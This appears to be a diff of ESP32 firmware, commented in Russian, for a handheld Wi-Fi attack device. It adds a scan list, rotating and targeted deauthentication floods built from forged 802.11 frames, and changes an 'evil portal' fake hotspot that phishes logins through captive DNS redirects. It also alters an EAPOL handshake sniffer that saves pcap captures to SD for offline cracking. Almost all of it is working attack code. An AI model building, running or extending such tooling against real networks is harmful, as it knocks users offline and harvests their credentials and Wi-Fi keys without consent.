@@ -1,8 +1,12 @@
 // Блок WIFI (встроенное радио ESP32 — общее с BT; BLE из Wi-Fi пути НЕ трогать).
 // Канон скана: sync, hidden, 300 мс/канал (120 -> таймаут scanComplete по core
-// 2.0.17), scanDelete перед стартом. Инъекция/снифф — атакующие блоки (этап 2+),
-// смена режимов радио — только через ядро.
-// Функции v0.4.1: deauth-спам, evil portal (AP+DNS+web), сниффер EAPOL → SD.
+// 2.0.17), scanDelete перед стартом. Инъекция/снифф — атакующие функции,
+// смена режимов радио — только отсюда. Смена канала инжекции: ПЕРЕЗАПУСК AP на
+// канале цели (softAP ch-аргумент), esp_wifi_set_channel в чистом AP не
+// применяется — урок v2.0.3.
+// Функции v0.5.0: SCAN (список AP на экране), DEAUTH SPAM (все AP, ротация),
+// DEAUTH TARGET (выбор цели энкодером), evil portal (AP+DNS+web),
+// сниффер EAPOL → SD (/handshakes/<SSID>_<bssid>.pcap).
 #pragma once
 #include <WiFi.h>
 #include "esp_wifi.h"
@@ -14,9 +18,14 @@
 #include "b_sd.h"
 
 static bool wfOk = false;
-static int wfN = -1;
 static char wfVerdict[8] = "--";
 static bool wfBusy = false;
+
+// Кэш результатов скана: один скан на все функции (UI, деаут, HS-имена).
+#define WF_AP_MAX 16
+struct ApInfo { uint8_t bssid[6]; char ssid[33]; int ch; int rssi; };
+static ApInfo s_aps[WF_AP_MAX];
+static int s_apN = 0;
 
 static bool wfReady() { return wfOk; }
 
@@ -27,18 +36,29 @@ static void wfInit() {
   snprintf(wfVerdict, sizeof wfVerdict, "OK");
 }
 
+// Единая точка скана: заполняет s_aps, закрывает async-скан. Возвращает число AP.
+static int wfScanList(bool hidden) {
+  WiFi.scanDelete();
+  int n = WiFi.scanNetworks(false, hidden, false, 300); // sync, 300ms/chan
+  s_apN = n < 0 ? 0 : (n > WF_AP_MAX ? WF_AP_MAX : n);
+  for (int i = 0; i < s_apN; i++) {
+    memcpy(s_aps[i].bssid, WiFi.BSSID(i), 6);
+    WiFi.SSID(i).toCharArray(s_aps[i].ssid, 33);
+    s_aps[i].ch = WiFi.channel(i);
+    s_aps[i].rssi = WiFi.RSSI(i);
+  }
+  WiFi.scanDelete();
+  return s_apN;
+}
+
 static void wfSelftest() {
   gfxHeader("TEST WIFI");
-  WiFi.scanDelete();
   uint32_t t0 = millis();
-  int n = WiFi.scanNetworks(false, true, false, 300); // sync, hidden, 300ms/chan
+  int n = wfScanList(true);
   uint32_t ms = millis() - t0;
-  wfN = n;
-  gfxRow(n >= 0, "1 scan n=%d %lums", n, ms);
+  gfxRow(n >= 0 && ms < 20000, "1 scan n=%d %lums", n, ms);
   for (int i = 0; i < n && i < 4; i++)
-    logf("  ap %2d '%s' ch=%d rssi=%d", i, WiFi.SSID(i).c_str(), WiFi.channel(i), WiFi.RSSI(i));
-  WiFi.scanDelete();
-  gfxNote("  list in serial");
+    gfxRow(true, "  %-14s c%02d %4d", s_aps[i].ssid, s_aps[i].ch, s_aps[i].rssi);
   wfOk = (n >= 0 && ms < 20000);
   snprintf(wfVerdict, sizeof wfVerdict, wfOk ? "OK" : "FAIL");
 }
@@ -52,7 +72,48 @@ static bool wfStopRequested() {
 static void wfBeginBusy() { wfBusy = true; enc.poll(); }
 static void wfEndBusy()   { wfBusy = false; }
 
-// ---------- 1. Deauth-спам ----------
+// UI списка AP: 5 строк 6x8, окно с прокруткой.
+// Вход: title, hint. Выход: -1 = выход (long, или клик при clickExit),
+// иначе индекс выбранного AP (клик).
+static int wfApListUi(const char* title, const char* hint, bool clickExit) {
+  int n = s_apN, sel = 0;
+  for (;;) {
+    gfxHeader(title);
+    if (n == 0) gfxNote("no nets (scan fail?)");
+    int first = 0;
+    if (n > 5) {
+      first = sel - 2;
+      if (first < 0) first = 0;
+      if (first > n - 5) first = n - 5;
+    }
+    for (int i = first; i < first + 5 && i < n; i++) {
+      tft.setTextFont(1);
+      tft.setTextColor(i == sel ? TFT_YELLOW : TFT_WHITE);
+      tft.setCursor(0, gfxY);
+      tft.printf("%c%-15s c%02d %4d", i == sel ? '>' : ' ', s_aps[i].ssid,
+                 s_aps[i].ch, s_aps[i].rssi);
+      gfxY += 10;
+    }
+    gfxNote(hint);
+    int d = enc.ticks();
+    int ev = enc.poll();
+    if (n > 0 && d) sel = ((sel + d) % n + n) % n;
+    if (ev == 2) return -1;
+    if (ev == 1 && (clickExit || n == 0)) return -1;
+    if (ev == 1 && !clickExit) return sel;
+    delay(20);
+  }
+}
+
+// ---------- 1. SCAN: список сетей на экране ----------
+static void wfScanView() {
+  gfxHeader("WIFI SCAN");
+  gfxNote("scanning...");
+  wfScanList(true);
+  wfApListUi("AP SCAN", "turn=sel click=exit", true);
+}
+
+// ---------- 2/3. Deauth: ротор по AP и цель по выбору ----------
 static uint8_t s_deauthFrame[26];
 static void buildDeauth(const uint8_t* bssid) {
   memset(s_deauthFrame, 0, sizeof s_deauthFrame);
@@ -64,45 +125,76 @@ static void buildDeauth(const uint8_t* bssid) {
   s_deauthFrame[24] = 0x02; s_deauthFrame[25] = 0x00;        // reason: leaving
 }
 
+// Инъекция идёт с WIFI_IF_AP; канал инжекции = канал AP: старт AP на канале
+// цели (ap_config.ap.channel — единственный применяемый путь в чистом AP).
+static void wfApOnCh(int ch) {
+  WiFi.softAPdisconnect(true);
+  WiFi.softAP("ONI-mgmt", nullptr, ch, 0, 10);
+  delay(80);
+}
+// Строка статуса поверх графической области (y=64, font1)
+static void wfSpamPrintf(const char* fmt, ...) {
+  va_list ap; char b[48];
+  va_start(ap, fmt); vsnprintf(b, sizeof b, fmt, ap); va_end(ap);
+  tft.setTextFont(1); tft.setTextColor(TFT_YELLOW);
+  tft.setCursor(0, 64);
+  tft.print(b);
+}
+
 static void wfDeauthSpam() {
-  gfxHeader("WIFI DEAUTH SPAM");
+  gfxHeader("DEAUTH SPAM ALL");
   gfxNote("scan...");
-  if (!wfOk) { gfxNote("wifi fail"); return; }
-  WiFi.scanDelete();
-  int n = WiFi.scanNetworks(false, false, false, 300);
-  gfxRow(n > 0, "1 scan n=%d", n);
-  if (n <= 0) { WiFi.scanDelete(); return; }
-  int apCount = min(n, 12);
-  WiFi.softAP("ONI-mgmt", nullptr, 1, 0, 10); // инъекция идёт с WIFI_IF_AP
-  delay(100);
+  int n = wfScanList(true);
+  gfxRow(n > 0, "%d aps, rot key=stop", n);
+  if (n <= 0) return;
   wfBeginBusy();
   long sent = 0;
   int i = 0;
   while (wfBusy && !wfStopRequested()) {
-    int idx = i % apCount;
-    int ch = WiFi.channel(idx);
-    uint8_t bssid[6];
-    memcpy(bssid, WiFi.BSSID(idx), 6);
-    esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-    buildDeauth(bssid);
-    for (int k = 0; k < 8; k++) {
+    ApInfo& a = s_aps[i % n];
+    wfApOnCh(a.ch);
+    buildDeauth(a.bssid);
+    for (int k = 0; k < 16 && wfBusy && !wfStopRequested(); k++) {
       esp_wifi_80211_tx(WIFI_IF_AP, s_deauthFrame, 26, false);
       sent++;
       delay(2);
     }
-    tft.setTextFont(1); tft.setTextColor(TFT_YELLOW);
-    tft.setCursor(0, 57);
-    tft.printf("AP %d/%d ch%d sent=%ld", idx + 1, apCount, ch, sent);
+    wfSpamPrintf("AP %d/%d c%02d sent=%ld", i % n + 1, n, a.ch, sent);
     i++;
   }
   WiFi.softAPdisconnect(true);
-  WiFi.scanDelete();
   wfEndBusy();
-  gfxNote("STOP: key pressed");
-  logf("[deauth] stopped sent=%ld", sent);
+  logf("[deauth] rot stopped sent=%ld", sent);
 }
 
-// ---------- 2. Evil portal (AP + captive redirect) ----------
+static void wfDeauthTarget() {
+  gfxHeader("DEAUTH TARGET");
+  gfxNote("scan...");
+  wfScanList(true);
+  int idx = wfApListUi("DEAUTH TARGET", "turn=sel click=run long=back", false);
+  if (idx < 0) return;
+  ApInfo& a = s_aps[idx];
+  gfxHeader("DEAUTH TARGET");
+  gfxRow(true, "%-15s c%02d %4d", a.ssid, a.ch, a.rssi);
+  gfxNote("inj AP on target ch key=stop");
+  wfApOnCh(a.ch);
+  buildDeauth(a.bssid);
+  wfBeginBusy();
+  long sent = 0;
+  while (wfBusy && !wfStopRequested()) {
+    for (int k = 0; k < 32; k++) {
+      esp_wifi_80211_tx(WIFI_IF_AP, s_deauthFrame, 26, false);
+      sent++;
+      delay(2);
+    }
+    wfSpamPrintf("sent=%ld ch%d", sent, a.ch);
+  }
+  WiFi.softAPdisconnect(true);
+  wfEndBusy();
+  logf("[deauth] target '%s' stopped sent=%ld", a.ssid, sent);
+}
+
+// ---------- 4. Evil portal (AP + captive redirect) ----------
 static DNSServer s_dns;
 static WebServer* s_web = nullptr;
 static const char* PORTAL_SSID = "Free Wi-Fi ONI";
@@ -133,7 +225,10 @@ static void wfEvilPortal() {
   delay(200);
   IPAddress ip = WiFi.softAPIP();
   s_dns.start(53, "*", ip);
-  if (!s_web) s_web = new WebServer(80);
+  // Чистый WebServer на каждую сессию: повторная регистрация хендлеров на
+  // живом объекте удваивала бы обработку /login (дубли логов).
+  if (s_web) { s_web->close(); delete s_web; }
+  s_web = new WebServer(80);
   s_web->on("/generate_204", wfPortalHandler);   // Android
   s_web->on("/hotspot-detect.html", wfPortalHandler); // iOS
   s_web->on("/library.js", wfPortalHandler);     // iOS captive check
@@ -162,26 +257,27 @@ static void wfEvilPortal() {
     int c = WiFi.softAPgetStationNum();
     if (c > cli) logf("[portal] client connected n=%d", c);
     cli = c;
-    tft.setTextFont(1); tft.setTextColor(TFT_YELLOW);
-    tft.setCursor(0, 57);
-    tft.printf("clients=%d heap=%u", cli, ESP.getFreeHeap());
+    wfSpamPrintf("clients=%d heap=%u", cli, ESP.getFreeHeap());
     delay(5);
   }
   s_web->close();
+  delete s_web;
+  s_web = nullptr;
   s_dns.stop();
   WiFi.softAPdisconnect(true);
   wfEndBusy();
   gfxNote("STOP: portal off");
 }
 
-// ---------- 3. Сниффер EAPOL (4-way handshake) → SD ----------
-// Кадры EAPOL пишутся в /handshakes/<SSID>_<bssid>.pcap (имя сети в имени файла).
+// ---------- 5. Сниффер EAPOL (4-way handshake) → SD ----------
+// Кадры EAPOL пишутся в /handshakes/<SSID>_<bssid>.pcap. SSID берётся из
+// кэша wfScanList() ДО включения promisc: скан внутри promisc невозможен
+// (WIFI_SCAN_FAILED) — имя цели в имени файла решается из pre-scan.
 #define HS_MAX_FILES 8
 #define HS_Q_LEN 32
 struct HsPkt { uint16_t len; uint32_t ms; uint8_t bssid[6]; uint8_t data[128]; };
 static volatile HsPkt s_hsQ[HS_Q_LEN];
 static volatile uint8_t s_hsW = 0, s_hsR = 0;
-static char s_ssidMap[HS_MAX_FILES][33];
 static uint8_t s_hsBssid[HS_MAX_FILES][6];
 static File s_hsFile[HS_MAX_FILES];
 static int s_hsCount = 0;
@@ -229,14 +325,10 @@ static int hsFindOrCreate(const uint8_t* bssid) {
   int i = s_hsCount;
   memcpy(s_hsBssid[i], bssid, 6);
   char ssid[33]; strcpy(ssid, "?");
-  int n = WiFi.scanNetworks(false, true, true, 100); // в памяти, быстро
-  for (int a = 0; a < n; a++) {
-    if (memcmp(WiFi.BSSID(a), bssid, 6) == 0) { WiFi.SSID(a).toCharArray(ssid, 33); break; }
-  }
-  WiFi.scanDelete();
+  for (int a = 0; a < s_apN; a++)
+    if (memcmp(s_aps[a].bssid, bssid, 6) == 0) { strcpy(ssid, s_aps[a].ssid); break; }
   for (char* c = ssid; *c; c++)
     if (!(isalnum((unsigned char)*c) || *c == '_' || *c == '-')) *c = '_';
-  snprintf(s_ssidMap[i], 33, "%s", ssid);
   char path[80];
   snprintf(path, sizeof path, "/handshakes/%s_%02X%02X%02X%02X%02X%02X.pcap",
            ssid, bssid[0], bssid[1], bssid[2], bssid[3], bssid[4], bssid[5]);
@@ -251,7 +343,10 @@ static int hsFindOrCreate(const uint8_t* bssid) {
 
 static void wfHandshakeSniff() {
   gfxHeader("WIFI HSNIFF");
+  gfxNote("pre-scan (ssid names)...");
+  int cached = wfScanList(true);
   if (!sdBeginWork()) { gfxNote("SD mount FAIL"); return; }
+  gfxRow(cached > 0, "nets cached=%d", cached);
   gfxNote("promisc ch1-11 key=stop");
   esp_wifi_set_promiscuous_rx_cb(hsRxCb);
   esp_wifi_set_promiscuous(true);
@@ -276,9 +371,7 @@ static void wfHandshakeSniff() {
       }
       total++;
     }
-    tft.setTextFont(1); tft.setTextColor(TFT_YELLOW);
-    tft.setCursor(0, 57);
-    tft.printf("eapol=%ld nets=%d ch%d", total, s_hsCount, ch);
+    wfSpamPrintf("eapol=%ld nets=%d ch%d", total, s_hsCount, ch);
     delay(2);
   }
   esp_wifi_set_promiscuous(false);
